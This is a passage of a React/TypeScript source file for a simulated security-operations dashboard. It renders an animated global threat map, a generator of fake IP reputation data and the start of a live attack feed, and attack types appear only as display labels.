@@ -1,0 +1,1277 @@
+     1→     1→"use client";
+     2→     2→
+     3→     3→import { useCallback, useEffect, useMemo, useRef, useState } from "react";
+     4→     4→import { motion, AnimatePresence } from "framer-motion";
+     5→     5→import {
+     6→     6→  Globe2, ShieldX, ShieldCheck, Activity,
+     7→     7→  Pause, Play, Search, Ban, Database, Bug,
+     8→     8→  Bot, RefreshCw, Terminal, Radar, KeyRound, FolderTree, Zap, Eye,
+     9→     9→  Network, Flag, Clock, Siren,
+    10→    10→} from "lucide-react";
+    11→    11→import {
+    12→    12→  AreaChart, Area, XAxis, YAxis, Tooltip, ResponsiveContainer,
+    13→    13→  CartesianGrid,
+    14→    14→} from "recharts";
+    15→    15→import { toast } from "sonner";
+    16→    16→
+    17→    17→import { GlassCard, SectionHeader, StatTile, Pill } from "../shared";
+    18→    18→import { useSentinel } from "@/lib/sentinelos/store";
+    19→    19→import {
+    20→    20→  GEO_NODES, makeThreat, seedThreats, THREAT_TYPE_LABEL, SEVERITY_META,
+    21→    21→} from "@/lib/sentinelos/data";
+    22→    22→import type { ThreatEvent, Severity } from "@/lib/sentinelos/types";
+    23→    23→import {
+    24→    24→  Select, SelectContent, SelectItem, SelectTrigger, SelectValue,
+    25→    25→} from "@/components/ui/select";
+    26→    26→import { Input } from "@/components/ui/input";
+    27→    27→import { Button } from "@/components/ui/button";
+    28→    28→import { cn } from "@/lib/utils";
+    29→    29→
+    30→    30→/* ------------------------------------------------------------------ */
+    31→    31→/* Helpers                                                            */
+    32→    32→/* ------------------------------------------------------------------ */
+    33→    33→
+    34→    34→// Equirectangular projection onto a 1000 x 500 viewBox
+    35→    35→const MAP_W = 1000;
+    36→    36→const MAP_H = 500;
+    37→    37→function project(lng: number, lat: number) {
+    38→    38→  return {
+    39→    39→    x: ((lng + 180) / 360) * MAP_W,
+    40→    40→    y: ((90 - lat) / 180) * MAP_H,
+    41→    41→  };
+    42→    42→}
+    43→    43→
+    44→    44→// "Your infra" marker — Virginia / US-East-1 area
+    45→    45→const INFRA = { lat: 38.5, lng: -77.4, city: "US-EAST-1", countryCode: "US" };
+    46→    46→
+    47→    47→// Threat type → color (CSS var hex from --cy-*)
+    48→    48→const TYPE_COLOR: Record<ThreatEvent["type"], string> = {
+    49→    49→  sqli: "#22e3ff",
+    50→    50→  xss: "#c026ff",
+    51→    51→  bruteforce: "#ffb020",
+    52→    52→  ddos: "#ff3860",
+    53→    53→  "path-traversal": "#8b5cff",
+    54→    54→  bot: "#00ffa3",
+    55→    55→  csrf: "#ffb020",
+    56→    56→  rce: "#ff3860",
+    57→    57→  scanning: "#22e3ff",
+    58→    58→};
+    59→    59→
+    60→    60→const TYPE_ICON: Record<ThreatEvent["type"], React.ComponentType<{ className?: string }>> = {
+    61→    61→  sqli: Database,
+    62→    62→  xss: Bug,
+    63→    63→  bruteforce: KeyRound,
+    64→    64→  ddos: Zap,
+    65→    65→  "path-traversal": FolderTree,
+    66→    66→  bot: Bot,
+    67→    67→  csrf: RefreshCw,
+    68→    68→  rce: Terminal,
+    69→    69→  scanning: Radar,
+    70→    70→};
+    71→    71→
+    72→    72→// Continents as polygons of [lng, lat] coordinates. Hand-tuned but recognizable.
+    73→    73→const CONTINENTS: [number, number][][] = [
+    74→    74→  // North America (incl. Alaska, Canada, US, Mexico, Central)
+    75→    75→  [
+    76→    76→    [-168, 65], [-140, 70], [-120, 70], [-90, 75], [-65, 65], [-55, 50],
+    77→    77→    [-65, 45], [-75, 35], [-80, 25], [-90, 28], [-97, 25], [-105, 22],
+    78→    78→    [-95, 16], [-92, 14], [-100, 18], [-110, 23], [-115, 30], [-122, 37],
+    79→    79→    [-124, 48], [-135, 58], [-150, 60], [-168, 65],
+    80→    80→  ],
+    81→    81→  // Greenland
+    82→    82→  [
+    83→    83→    [-55, 82], [-25, 82], [-20, 75], [-25, 65], [-45, 60], [-55, 70], [-58, 78],
+    84→    84→  ],
+    85→    85→  // South America
+    86→    86→  [
+    87→    87→    [-78, 12], [-65, 8], [-50, 0], [-35, -5], [-40, -23], [-48, -28],
+    88→    88→    [-58, -38], [-70, -55], [-75, -50], [-78, -40], [-82, -20], [-80, 0],
+    89→    89→  ],
+    90→    90→  // Europe (incl. Scandinavia)
+    91→    91→  [
+    92→    92→    [-10, 36], [0, 43], [10, 45], [15, 38], [28, 41], [35, 45], [40, 50],
+    93→    93→    [30, 60], [25, 70], [10, 65], [5, 60], [-8, 55], [-10, 50],
+    94→    94→  ],
+    95→    95→  // Africa
+    96→    96→  [
+    97→    97→    [-17, 14], [-10, 30], [10, 33], [25, 32], [35, 30], [40, 18], [50, 12],
+    98→    98→    [45, 0], [40, -15], [30, -28], [18, -35], [15, -33], [10, -20],
+    99→    99→    [0, -5], [-10, 5], [-17, 12],
+   100→   100→  ],
+   101→   101→  // Arabian peninsula
+   102→   102→  [
+   103→   103→    [33, 30], [40, 32], [55, 25], [58, 18], [52, 12], [45, 12], [38, 18], [33, 25],
+   104→   104→  ],
+   105→   105→  // Russia / Northern Asia
+   106→   106→  [
+   107→   107→    [30, 60], [60, 70], [100, 75], [145, 70], [170, 65], [180, 68],
+   108→   108→    [175, 72], [160, 73], [140, 73], [120, 72], [100, 70], [80, 68],
+   109→   109→    [55, 65], [35, 60],
+   110→   110→  ],
+   111→   111→  // South Asia (India)
+   112→   112→  [
+   113→   113→    [65, 35], [78, 32], [88, 27], [92, 22], [88, 8], [78, 8], [73, 15], [68, 23],
+   114→   114→  ],
+   115→   115→  // East Asia (China, Korea, Japan)
+   116→   116→  [
+   117→   117→    [80, 45], [100, 50], [120, 50], [135, 45], [140, 35], [142, 40],
+   118→   118→    [140, 42], [135, 35], [125, 22], [110, 20], [100, 22], [95, 28],
+   119→   119→    [85, 35], [80, 40],
+   120→   120→  ],
+   121→   121→  // Indochina
+   122→   122→  [
+   123→   123→    [95, 22], [105, 22], [110, 12], [108, 8], [105, 5], [100, 5], [98, 12], [95, 18],
+   124→   124→  ],
+   125→   125→  // Maritime SE Asia (Indonesia, Philippines)
+   126→   126→  [
+   127→   127→    [95, 5], [115, 0], [125, -3], [140, -5], [140, -10], [120, -10],
+   128→   128→    [105, -8], [95, -5],
+   129→   129→  ],
+   130→   130→  // Australia
+   131→   131→  [
+   132→   132→    [113, -22], [125, -15], [140, -12], [150, -25], [148, -38],
+   133→   133→    [140, -38], [130, -32], [115, -32], [113, -28],
+   134→   134→  ],
+   135→   135→];
+   136→   136→
+   137→   137→function buildContinentPath(): string {
+   138→   138→  return CONTINENTS.map((poly) => {
+   139→   139→    const pts = poly.map(([lng, lat]) => project(lng, lat));
+   140→   140→    return (
+   141→   141→      pts
+   142→   142→        .map((p, i) => `${i === 0 ? "M" : "L"} ${p.x.toFixed(1)} ${p.y.toFixed(1)}`)
+   143→   143→        .join(" ") + " Z"
+   144→   144→    );
+   145→   145→  }).join(" ");
+   146→   146→}
+   147→   147→
+   148→   148→// Country code → flag emoji
+   149→   149→function flagEmoji(code: string): string {
+   150→   150→  if (!code || code.length !== 2) return "🏳️";
+   151→   151→  return code
+   152→   152→    .toUpperCase()
+   153→   153→    .split("")
+   154→   154→    .map((c) => String.fromCodePoint(0x1f1e6 + c.charCodeAt(0) - 65))
+   155→   155→    .join("");
+   156→   156→}
+   157→   157→
+   158→   158→// Relative time formatter ("2s ago", "5m ago")
+   159→   159→function relativeTime(ts: number, now: number): string {
+   160→   160→  const s = Math.max(0, Math.floor((now - ts) / 1000));
+   161→   161→  if (s < 60) return `${s}s ago`;
+   162→   162→  const m = Math.floor(s / 60);
+   163→   163→  if (m < 60) return `${m}m ago`;
+   164→   164→  const h = Math.floor(m / 60);
+   165→   165→  if (h < 24) return `${h}h ago`;
+   166→   166→  return `${Math.floor(h / 24)}d ago`;
+   167→   167→}
+   168→   168→
+   169→   169→// Quadratic bezier midpoint for arcs (lifts arc above the straight line)
+   170→   170→function arcGeometry(x1: number, y1: number, x2: number, y2: number) {
+   171→   171→  const mx = (x1 + x2) / 2;
+   172→   172→  const my = (y1 + y2) / 2;
+   173→   173→  const dx = x2 - x1;
+   174→   174→  const dy = y2 - y1;
+   175→   175→  const dist = Math.hypot(dx, dy) || 1;
+   176→   176→  // perpendicular offset (curve lifts by 22% of distance, capped)
+   177→   177→  const lift = Math.min(120, dist * 0.22);
+   178→   178→  const cx = mx - (dy / dist) * lift;
+   179→   179→  const cy = my + (dx / dist) * lift;
+   180→   180→  return {
+   181→   181→    p0: { x: x1, y: y1 },
+   182→   182→    p1: { x: cx, y: cy },
+   183→   183→    p2: { x: x2, y: y2 },
+   184→   184→    d: `M ${x1.toFixed(1)} ${y1.toFixed(1)} Q ${cx.toFixed(1)} ${cy.toFixed(1)} ${x2.toFixed(1)} ${y2.toFixed(1)}`,
+   185→   185→  };
+   186→   186→}
+   187→   187→
+   188→   188→function bezierPoint(t: number, p0: { x: number; y: number }, p1: { x: number; y: number }, p2: { x: number; y: number }) {
+   189→   189→  const mt = 1 - t;
+   190→   190→  return {
+   191→   191→    x: mt * mt * p0.x + 2 * mt * t * p1.x + t * t * p2.x,
+   192→   192→    y: mt * mt * p0.y + 2 * mt * t * p1.y + t * t * p2.y,
+   193→   193→  };
+   194→   194→}
+   195→   195→
+   196→   196→// Deterministic IP→intel for stable "lookup" results
+   197→   197→function hashStr(s: string): number {
+   198→   198→  let h = 2166136261 >>> 0;
+   199→   199→  for (let i = 0; i < s.length; i++) {
+   200→   200→    h ^= s.charCodeAt(i);
+   201→   201→    h = Math.imul(h, 16777619);
+   202→   202→  }
+   203→   203→  return h >>> 0;
+   204→   204→}
+   205→   205→
+   206→   206→function ipToInt(ip: string): number {
+   207→   207→  const parts = ip.split(".").map((p) => parseInt(p, 10));
+   208→   208→  if (parts.length === 4 && parts.every((p) => !isNaN(p) && p >= 0 && p <= 255)) {
+   209→   209→    return ((parts[0] << 24) | (parts[1] << 16) | (parts[2] << 8) | parts[3]) >>> 0;
+   210→   210→  }
+   211→   211→  return hashStr(ip);
+   212→   212→}
+   213→   213→
+   214→   214→interface IpIntel {
+   215→   215→  ip: string;
+   216→   216→  reputation: number;
+   217→   217→  abuseConfidence: number;
+   218→   218→  country: string;
+   219→   219→  countryCode: string;
+   220→   220→  asn: string;
+   221→   221→  org: string;
+   222→   222→  openPorts: number[];
+   223→   223→  firstSeen: string;
+   224→   224→  lastSeen: string;
+   225→   225→  attackTypes: ThreatEvent["type"][];
+   226→   226→  riskLabel: "Malicious" | "Suspicious" | "Clean";
+   227→   227→}
+   228→   228→
+   229→   229→const COUNTRY_NAMES: Record<string, string> = {
+   230→   230→  CN: "China", RU: "Russia", UA: "Ukraine", IR: "Iran", BR: "Brazil",
+   231→   231→  NG: "Nigeria", IN: "India", ID: "Indonesia", VN: "Vietnam", BG: "Bulgaria",
+   232→   232→  US: "United States", DE: "Germany", NL: "Netherlands", KR: "South Korea",
+   233→   233→};
+   234→   234→
+   235→   235→function generateIpIntel(ip: string): IpIntel {
+   236→   236→  const h = ipToInt(ip);
+   237→   237→  const countries = Object.keys(COUNTRY_NAMES);
+   238→   238→  const cc = countries[h % countries.length];
+   239→   239→  const country = COUNTRY_NAMES[cc];
+   240→   240→  const abuse = 30 + (h % 70); // 30–99
+   241→   241→  const reputation = Math.max(1, 100 - abuse);
+   242→   242→  // Use unsigned right shift so indices stay non-negative even for h ≥ 2^31
+   243→   243→  const ports = [22, 80, 443, 8080, 3389].filter((_, i) => (h >>> i) & 1);
+   244→   244→  if (ports.length === 0) ports.push(80, 443);
+   245→   245→  const allTypes: ThreatEvent["type"][] = [
+   246→   246→    "sqli", "xss", "bruteforce", "ddos", "path-traversal", "bot", "csrf", "rce", "scanning",
+   247→   247→  ];
+   248→   248→  const atk: ThreatEvent["type"][] = [];
+   249→   249→  for (let i = 0; i < 3; i++) {
+   250→   250→    const t = allTypes[(h >>> (i * 4)) % allTypes.length];
+   251→   251→    if (t && !atk.includes(t)) atk.push(t);
+   252→   252→  }
+   253→   253→  // Safety: always have at least one entry
+   254→   254→  if (atk.length === 0) atk.push("sqli");
+   255→   255→  const daysAgo = 1 + (h % 400);
+   256→   256→  const firstSeen = new Date(Date.now() - daysAgo * 24 * 3600 * 1000).toISOString().slice(0, 10);
+   257→   257→  const lastSeen = new Date(Date.now() - (h % 36) * 3600 * 1000).toISOString().slice(0, 16).replace("T", " ") + " UTC";
+   258→   258→  const risk: IpIntel["riskLabel"] = abuse >= 75 ? "Malicious" : abuse >= 45 ? "Suspicious" : "Clean";
+   259→   259→  return {
+   260→   260→    ip,
+   261→   261→    reputation,
+   262→   262→    abuseConfidence: abuse,
+   263→   263→    country,
+   264→   264→    countryCode: cc,
+   265→   265→    asn: `AS${10000 + (h % 60000)}`,
+   266→   266→    org: ["Bulletproof Hosting LLC", "Tor Exit Relay", "DigitalOcean LLC", "OVH SAS", "Choopa LLC", "Bodis LLC"][h % 6],
+   267→   267→    openPorts: ports,
+   268→   268→    firstSeen,
+   269→   269→    lastSeen,
+   270→   270→    attackTypes: atk,
+   271→   271→    riskLabel: risk,
+   272→   272→  };
+   273→   273→}
+   274→   274→
+   275→   275→/* ------------------------------------------------------------------ */
+   276→   276→/* Sub-component: Animated attack arc                                 */
+   277→   277→/* ------------------------------------------------------------------ */
+   278→   278→
+   279→   279→interface ArcData {
+   280→   280→  id: string;
+   281→   281→  d: string;
+   282→   282→  color: string;
+   283→   283→  label: string;
+   284→   284→  severity: Severity;
+   285→   285→  targetX: number;
+   286→   286→  targetY: number;
+   287→   287→  p0: { x: number; y: number };
+   288→   288→  p1: { x: number; y: number };
+   289→   289→  p2: { x: number; y: number };
+   290→   290→}
+   291→   291→
+   292→   292→function AttackArc({ arc, onDone }: { arc: ArcData; onDone: (id: string) => void }) {
+   293→   293→  // Pre-compute 12 keyframes along the bezier for the traveling projectile
+   294→   294→  const kfs = Array.from({ length: 12 }, (_, i) => {
+   295→   295→    const t = i / 11;
+   296→   296→    return bezierPoint(t, arc.p0, arc.p1, arc.p2);
+   297→   297→  });
+   298→   298→  const cxKeyframes = kfs.map((p) => p.x);
+   299→   299→  const cyKeyframes = kfs.map((p) => p.y);
+   300→   300→
+   301→   301→  return (
+   302→   302→    <g>
+   303→   303→      {/* Faint persistent trail behind the arc */}
+   304→   304→      <path
+   305→   305→        d={arc.d}
+   306→   306→        fill="none"
+   307→   307→        stroke={arc.color}
+   308→   308→        strokeWidth={0.6}
+   309→   309→        strokeOpacity={0.18}
+   310→   310→      />
+   311→   311→      {/* Drawn glowing arc */}
+   312→   312→      <motion.path
+   313→   313→        d={arc.d}
+   314→   314→        fill="none"
+   315→   315→        stroke={arc.color}
+   316→   316→        strokeWidth={1.5}
+   317→   317→        strokeLinecap="round"
+   318→   318→        initial={{ pathLength: 0, opacity: 0 }}
+   319→   319→        animate={{ pathLength: 1, opacity: [0, 1, 1, 0.6] }}
+   320→   320→        transition={{ duration: 1.4, ease: "easeInOut", times: [0, 0.15, 0.75, 1] }}
+   321→   321→        style={{ filter: `drop-shadow(0 0 5px ${arc.color})` }}
+   322→   322→      />
+   323→   323→      {/* Traveling projectile */}
+   324→   324→      <motion.circle
+   325→   325→        r={3}
+   326→   326→        fill={arc.color}
+   327→   327→        initial={{ cx: arc.p0.x, cy: arc.p0.y, opacity: 0 }}
+   328→   328→        animate={{
+   329→   329→          cx: cxKeyframes,
+   330→   330→          cy: cyKeyframes,
+   331→   331→          opacity: [0, 1, 1, 0],
+   332→   332→        }}
+   333→   333→        transition={{ duration: 1.4, ease: "easeInOut", times: [0, 0.1, 0.8, 1] }}
+   334→   334→        style={{ filter: `drop-shadow(0 0 6px ${arc.color})` }}
+   335→   335→      />
+   336→   336→      {/* Impact ripple — expanding ring */}
+   337→   337→      <motion.circle
+   338→   338→        cx={arc.targetX}
+   339→   339→        cy={arc.targetY}
+   340→   340→        r={4}
+   341→   341→        fill="none"
+   342→   342→        stroke={arc.color}
+   343→   343→        strokeWidth={1.5}
+   344→   344→        initial={{ scale: 0.2, opacity: 0 }}
+   345→   345→        animate={{ scale: [0.2, 4, 6], opacity: [0, 0.9, 0] }}
+   346→   346→        transition={{ duration: 1.2, delay: 1.3, ease: "easeOut" }}
+   347→   347→        onAnimationComplete={() => onDone(arc.id)}
+   348→   348→        style={{ transformOrigin: `${arc.targetX}px ${arc.targetY}px` }}
+   349→   349→      />
+   350→   350→      {/* Impact flash */}
+   351→   351→      <motion.circle
+   352→   352→        cx={arc.targetX}
+   353→   353→        cy={arc.targetY}
+   354→   354→        r={5}
+   355→   355→        fill={arc.color}
+   356→   356→        initial={{ scale: 0, opacity: 0 }}
+   357→   357→        animate={{ scale: [0, 2.2, 0], opacity: [0, 1, 0] }}
+   358→   358→        transition={{ duration: 0.6, delay: 1.3, ease: "easeOut" }}
+   359→   359→        style={{ transformOrigin: `${arc.targetX}px ${arc.targetY}px` }}
+   360→   360→      />
+   361→   361→    </g>
+   362→   362→  );
+   363→   363→}
+   364→   364→
+   365→   365→/* ------------------------------------------------------------------ */
+   366→   366→/* Sub-component: Global Threat Map (HERO)                            */
+   367→   367→/* ------------------------------------------------------------------ */
+   368→   368→
+   369→   369→function GlobalThreatMap() {
+   370→   370→  const continentPath = useMemo(() => buildContinentPath(), []);
+   371→   371→  const [arcs, setArcs] = useState<ArcData[]>([]);
+   372→   372→  const [paused, setPaused] = useState(false);
+   373→   373→  const idRef = useRef(0);
+   374→   374→
+   375→   375→  const infraPos = project(INFRA.lng, INFRA.lat);
+   376→   376→
+   377→   377→  // Normalize attack counts for dot sizing
+   378→   378→  const maxAttacks = Math.max(...GEO_NODES.map((n) => n.attacks));
+   379→   379→
+   380→   380→  // Spawn arcs
+   381→   381→  useEffect(() => {
+   382→   382→    if (paused) return;
+   383→   383→    const spawn = () => {
+   384→   384→      const src = GEO_NODES[Math.floor(Math.random() * GEO_NODES.length)];
+   385→   385→      const srcPos = project(src.lng, src.lat);
+   386→   386→      const types = Object.keys(TYPE_COLOR) as ThreatEvent["type"][];
+   387→   387→      const type = types[Math.floor(Math.random() * types.length)];
+   388→   388→      const severities: Severity[] = ["critical", "high", "medium", "low", "info"];
+   389→   389→      const severity = severities[Math.floor(Math.random() * severities.length)];
+   390→   390→      const id = `arc-${idRef.current++}`;
+   391→   391→      const geo = arcGeometry(srcPos.x, srcPos.y, infraPos.x, infraPos.y);
+   392→   392→      const arc: ArcData = {
+   393→   393→        id,
+   394→   394→        d: geo.d,
+   395→   395→        color: TYPE_COLOR[type],
+   396→   396→        label: THREAT_TYPE_LABEL[type],
+   397→   397→        severity,
+   398→   398→        targetX: infraPos.x,
+   399→   399→        targetY: infraPos.y,
+   400→   400→        p0: geo.p0,
+   401→   401→        p1: geo.p1,
+   402→   402→        p2: geo.p2,
+   403→   403→      };
+   404→   404→      setArcs((prev) => [...prev.slice(-8), arc]); // keep max 9 alive
+   405→   405→    };
+   406→   406→    spawn(); // initial
+   407→   407→    const id = setInterval(spawn, 1500);
+   408→   408→    return () => clearInterval(id);
+   409→   409→  }, [paused, infraPos.x, infraPos.y]);
+   410→   410→
+   411→   411→  const removeArc = useCallback((id: string) => {
+   412→   412→    setArcs((prev) => prev.filter((a) => a.id !== id));
+   413→   413→  }, []);
+   414→   414→
+   415→   415→  // Build meridian/parallel grid lines for the radar backdrop
+   416→   416→  const lngLines = Array.from({ length: 7 }, (_, i) => (i + 1) * 45 - 180); // every 30°, 6 lines
+   417→   417→  const latLines = Array.from({ length: 5 }, (_, i) => 60 - i * 30); // 60..-60
+   418→   418→
+   419→   419→  return (
+   420→   420→    <GlassCard className="relative overflow-hidden p-0">
+   421→   421→      {/* header strip */}
+   422→   422→      <div className="flex flex-wrap items-center justify-between gap-2 border-b border-white/5 px-4 py-3">
+   423→   423→        <div className="flex items-center gap-2">
+   424→   424→          <Globe2 className="h-4 w-4 accent-cyan" />
+   425→   425→          <h3 className="font-mono text-sm font-semibold tracking-wide">GLOBAL THREAT MAP</h3>
+   426→   426→          <span className="hidden font-mono text-[10px] uppercase tracking-wider text-muted-foreground sm:inline">
+   427→   427→            · real-time attack telemetry
+   428→   428→          </span>
+   429→   429→        </div>
+   430→   430→        <div className="flex items-center gap-2">
+   431→   431→          <Pill tone="red">
+   432→   432→            <span className="pulse-dot inline-block h-1.5 w-1.5 rounded-full bg-current align-middle" />
+   433→   433→            TRACKING
+   434→   434→          </Pill>
+   435→   435→          <Button
+   436→   436→            variant="outline"
+   437→   437→            size="sm"
+   438→   438→            className="h-7 gap-1.5 border-white/10 bg-white/[0.03] px-2 text-[11px] font-mono"
+   439→   439→            onClick={() => setPaused((p) => !p)}
+   440→   440→            aria-label={paused ? "Resume map animation" : "Pause map animation"}
+   441→   441→            aria-pressed={paused}
+   442→   442→          >
+   443→   443→            {paused ? <Play className="h-3 w-3" /> : <Pause className="h-3 w-3" />}
+   444→   444→            {paused ? "RESUME" : "PAUSE"}
+   445→   445→          </Button>
+   446→   446→        </div>
+   447→   447→      </div>
+   448→   448→
+   449→   449→      {/* map surface */}
+   450→   450→      <div className="relative aspect-[2/1] w-full overflow-hidden">
+   451→   451→        {/* radar grid backdrop */}
+   452→   452→        <div aria-hidden className="absolute inset-0 cyber-grid opacity-60" />
+   453→   453→        <div aria-hidden className="absolute inset-0 scanline opacity-40" />
+   454→   454→
+   455→   455→        <svg
+   456→   456→          viewBox={`0 0 ${MAP_W} ${MAP_H}`}
+   457→   457→          preserveAspectRatio="xMidYMid meet"
+   458→   458→          className="absolute inset-0 h-full w-full"
+   459→   459→          role="img"
+   460→   460→          aria-label="Global threat map showing real-time attack sources and trajectories"
+   461→   461→        >
+   462→   462→          <defs>
+   463→   463→            <radialGradient id="infra-glow" cx="50%" cy="50%" r="50%">
+   464→   464→              <stop offset="0%" stopColor="#00ffa3" stopOpacity="0.8" />
+   465→   465→              <stop offset="100%" stopColor="#00ffa3" stopOpacity="0" />
+   466→   466→            </radialGradient>
+   467→   467→            <linearGradient id="continent-fill" x1="0" y1="0" x2="0" y2="1">
+   468→   468→              <stop offset="0%" stopColor="rgba(34,227,255,0.10)" />
+   469→   469→              <stop offset="100%" stopColor="rgba(34,227,255,0.04)" />
+   470→   470→            </linearGradient>
+   471→   471→          </defs>
+   472→   472→
+   473→   473→          {/* meridians / parallels */}
+   474→   474→          <g stroke="rgba(34,227,255,0.08)" strokeWidth="0.5">
+   475→   475→            {lngLines.map((lng) => {
+   476→   476→              const { x } = project(lng, 0);
+   477→   477→              return <line key={`lng-${lng}`} x1={x} y1={0} x2={x} y2={MAP_H} />;
+   478→   478→            })}
+   479→   479→            {latLines.map((lat) => {
+   480→   480→              const { y } = project(0, lat);
+   481→   481→              return <line key={`lat-${lat}`} x1={0} y1={y} x2={MAP_W} y2={y} />;
+   482→   482→            })}
+   483→   483→          </g>
+   484→   484→
+   485→   485→          {/* continents */}
+   486→   486→          <path
+   487→   487→            d={continentPath}
+   488→   488→            fill="url(#continent-fill)"
+   489→   489→            stroke="rgba(34,227,255,0.35)"
+   490→   490→            strokeWidth="0.7"
+   491→   491→            strokeLinejoin="round"
+   492→   492→          />
+   493→   493→
+   494→   494→          {/* concentric radar circles around infra */}
+   495→   495→          <g stroke="rgba(0,255,163,0.18)" fill="none" strokeWidth="0.6">
+   496→   496→            {[80, 160, 240, 320].map((r) => (
+   497→   497→              <circle key={r} cx={infraPos.x} cy={infraPos.y} r={r} />
+   498→   498→            ))}
+   499→   499→          </g>
+   500→   500→          {/* sweeping radar pulse */}
+   501→   501→          <motion.circle
+   502→   502→            cx={infraPos.x}
+   503→   503→            cy={infraPos.y}
+   504→   504→            r={80}
+   505→   505→            fill="none"
+   506→   506→            stroke="rgba(0,255,163,0.5)"
+   507→   507→            strokeWidth="1"
+   508→   508→            initial={{ scale: 0.1, opacity: 0.7 }}
+   509→   509→            animate={{ scale: 4, opacity: 0 }}
+   510→   510→            transition={{ duration: 4, repeat: Infinity, ease: "easeOut" }}
+   511→   511→            style={{ transformOrigin: `${infraPos.x}px ${infraPos.y}px` }}
+   512→   512→          />
+   513→   513→
+   514→   514→          {/* animated attack arcs */}
+   515→   515→          <g>
+   516→   516→            <AnimatePresence>
+   517→   517→              {arcs.map((arc) => (
+   518→   518→                <g key={arc.id}>
+   519→   519→                  <AttackArc arc={arc} onDone={removeArc} />
+   520→   520→                </g>
+   521→   521→              ))}
+   522→   522→            </AnimatePresence>
+   523→   523→          </g>
+   524→   524→
+   525→   525→          {/* attack source nodes */}
+   526→   526→          {GEO_NODES.map((node) => {
+   527→   527→            const p = project(node.lng, node.lat);
+   528→   528→            const r = 2.5 + (node.attacks / maxAttacks) * 4.5;
+   529→   529→            const color = TYPE_COLOR[node.topType];
+   530→   530→            return (
+   531→   531→              <g key={node.city}>
+   532→   532→                {/* pulsing halo */}
+   533→   533→                <motion.circle
+   534→   534→                  cx={p.x}
+   535→   535→                  cy={p.y}
+   536→   536→                  r={r}
+   537→   537→                  fill={color}
+   538→   538→                  fillOpacity={0.18}
+   539→   539→                  initial={{ scale: 1, opacity: 0.7 }}
+   540→   540→                  animate={{ scale: [1, 2.6, 1], opacity: [0.7, 0, 0.7] }}
+   541→   541→                  transition={{ duration: 2.4, repeat: Infinity, ease: "easeInOut" }}
+   542→   542→                  style={{ transformOrigin: `${p.x}px ${p.y}px` }}
+   543→   543→                />
+   544→   544→                <circle
+   545→   545→                  cx={p.x}
+   546→   546→                  cy={p.y}
+   547→   547→                  r={r}
+   548→   548→                  fill={color}
+   549→   549→                  style={{ filter: `drop-shadow(0 0 4px ${color})` }}
+   550→   550→                />
+   551→   551→                <circle cx={p.x} cy={p.y} r={r * 0.4} fill="#fff" fillOpacity={0.9} />
+   552→   552→              </g>
+   553→   553→            );
+   554→   554→          })}
+   555→   555→
+   556→   556→          {/* "Your Infra" target marker */}
+   557→   557→          <g>
+   558→   558→            <circle cx={infraPos.x} cy={infraPos.y} r={28} fill="url(#infra-glow)" />
+   559→   559→            <motion.circle
+   560→   560→              cx={infraPos.x}
+   561→   561→              cy={infraPos.y}
+   562→   562→              r={6}
+   563→   563→              fill="none"
+   564→   564→              stroke="#00ffa3"
+   565→   565→              strokeWidth="1.5"
+   566→   566→              initial={{ scale: 1, opacity: 0.9 }}
+   567→   567→              animate={{ scale: [1, 3], opacity: [0.9, 0] }}
+   568→   568→              transition={{ duration: 1.8, repeat: Infinity, ease: "easeOut" }}
+   569→   569→              style={{ transformOrigin: `${infraPos.x}px ${infraPos.y}px` }}
+   570→   570→            />
+   571→   571→            <circle
+   572→   572→              cx={infraPos.x}
+   573→   573→              cy={infraPos.y}
+   574→   574→              r={4}
+   575→   575→              fill="#00ffa3"
+   576→   576→              style={{ filter: "drop-shadow(0 0 6px #00ffa3)" }}
+   577→   577→            />
+   578→   578→            <text
+   579→   579→              x={infraPos.x}
+   580→   580→              y={infraPos.y - 12}
+   581→   581→              fill="#00ffa3"
+   582→   582→              fontSize="10"
+   583→   583→              fontFamily="monospace"
+   584→   584→              textAnchor="middle"
+   585→   585→              style={{ textShadow: "0 0 6px rgba(0,255,163,0.8)" }}
+   586→   586→            >
+   587→   587→              YOUR INFRA
+   588→   588→            </text>
+   589→   589→          </g>
+   590→   590→        </svg>
+   591→   591→
+   592→   592→        {/* Legend */}
+   593→   593→        <div className="pointer-events-none absolute bottom-2 left-2 flex flex-wrap gap-1.5 rounded-md border border-white/10 bg-black/40 px-2 py-1.5 backdrop-blur-sm">
+   594→   594→          {(Object.keys(TYPE_COLOR) as ThreatEvent["type"][]).slice(0, 6).map((t) => (
+   595→   595→            <span key={t} className="flex items-center gap-1 font-mono text-[9px] text-muted-foreground">
+   596→   596→              <span
+   597→   597→                className="inline-block h-1.5 w-1.5 rounded-full"
+   598→   598→                style={{ background: TYPE_COLOR[t], boxShadow: `0 0 4px ${TYPE_COLOR[t]}` }}
+   599→   599→              />
+   600→   600→              {THREAT_TYPE_LABEL[t]}
+   601→   601→            </span>
+   602→   602→          ))}
+   603→   603→        </div>
+   604→   604→
+   605→   605→        {/* Top-right coords HUD */}
+   606→   606→        <div className="pointer-events-none absolute right-2 top-2 rounded-md border border-white/10 bg-black/40 px-2 py-1 font-mono text-[9px] uppercase tracking-wider text-muted-foreground backdrop-blur-sm">
+   607→   607→          <span className="accent-emerald">●</span> US-EAST-1 · {GEO_NODES.length} sources tracked
+   608→   608→        </div>
+   609→   609→      </div>
+   610→   610→    </GlassCard>
+   611→   611→  );
+   612→   612→}
+   613→   613→
+   614→   614→/* ------------------------------------------------------------------ */
+   615→   615→/* Sub-component: Live attack feed                                    */
+   616→   616→/* ------------------------------------------------------------------ */
+   617→   617→
+   618→   618→function AttackFeed() {
+   619→   619→  const [threats, setThreats] = useState<ThreatEvent[]>([]);
+   620→   620→  const [paused, setPaused] = useState(false);
+   621→   621→  const [now, setNow] = useState(Date.now());
+   622→   622→  const setGlobalMetrics = useSentinel((s) => s.setGlobalMetrics);
+   623→   623→
+   624→   624→  // Seed initial feed
+   625→   625→  useEffect(() => {
+   626→   626→    setThreats(seedThreats(12));
+   627→   627→  }, []);
+   628→   628→
+   629→   629→  // Ticking "now" for relative time
+   630→   630→  useEffect(() => {
+   631→   631→    const id = setInterval(() => setNow(Date.now()), 1000);
+   632→   632→    return () => clearInterval(id);
+   633→   633→  }, []);
+   634→   634→
+   635→   635→  // Stream new threats
+   636→   636→  useEffect(() => {
+   637→   637→    if (paused) return;
+   638→   638→    const id = setInterval(() => {
+   639→   639→      const t = makeThreat();
+   640→   640→      setThreats((prev) => [t, ...prev].slice(0, 40));
+   641→   641→      // global live counter sync (occasional)
+   642→   642→      if (Math.random() > 0.5) {
+   643→   643→        setGlobalMetrics({
+   644→   644→          activeThreats: Math.max(1, 8 + Math.floor(Math.random() * 16)),
+   645→   645→        });
+   646→   646→      }
